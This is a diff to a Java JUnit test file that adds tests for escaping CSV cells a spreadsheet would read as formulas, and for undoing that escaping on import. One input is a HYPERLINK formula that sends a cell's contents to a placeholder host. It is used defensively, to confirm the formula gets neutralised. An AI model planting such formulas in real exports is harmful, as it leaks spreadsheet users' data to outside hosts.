@@ -27,6 +27,7 @@ import java.util.List;
 
 import static org.junit.jupiter.api.Assertions.assertEquals;
 import static org.junit.jupiter.api.Assertions.assertFalse;
+import static org.junit.jupiter.api.Assertions.assertNull;
 import static org.junit.jupiter.api.Assertions.assertThrows;
 import static org.junit.jupiter.api.Assertions.assertTrue;
 
@@ -60,6 +61,30 @@ class CsvTest {
         assertEquals("\"cr\rhere\"", Csv.field("cr\rhere", ','));
         assertEquals("\"\"", Csv.field("", ','), "the empty text");
         assertEquals("", Csv.field(null, ','), "null: nothing at all");
+    }
+
+    @Test
+    void aTextASpreadsheetWouldReadAsAFormulaGetsAnApostropheFirst() {
+        for (String formula : List.of("=1+1", "+1", "-1", "@SUM(A1)", "\tx", "\rx", "＝1", "＋1", "－1", "＠x",
+                " =1", "\u0000=1", "\n=1", "'=1", "''-1")) {
+            assertEquals("'" + formula, Csv.neutralised(formula), formula);
+        }
+        for (String text : List.of("a=b", "'quoted'", "  x", "'", "", "2026-10-01", "x-1")) {
+            assertEquals(text, Csv.neutralised(text), text);
+        }
+        assertEquals("\"'=HYPERLINK(\"\"http://x/?d=\"\"&A1,\"\"click\"\")\"",
+                Csv.field(Csv.neutralised("=HYPERLINK(\"http://x/?d=\"&A1,\"click\")"), ','));
+        assertEquals("'=a;b", Csv.field(Csv.neutralised("=a;b"), ','), "quoted only as the separator asks");
+    }
+
+    @Test
+    void anImportRemovesTheApostropheAnExportAdded() {
+        for (String text : List.of("=1+1", "-1", "\rx", " =1", "'=1", "''-1", "a=b", "'quoted'", "'", "", "-")) {
+            assertEquals(text, Csv.restored(Csv.neutralised(text)), text);
+        }
+        assertEquals("-5", Csv.restored("'-5"), "a number a spreadsheet kept as text");
+        assertEquals("'x", Csv.restored("'x"), "an apostrophe before anything else is text");
+        assertNull(Csv.restored(null));
     }
 
     @Test
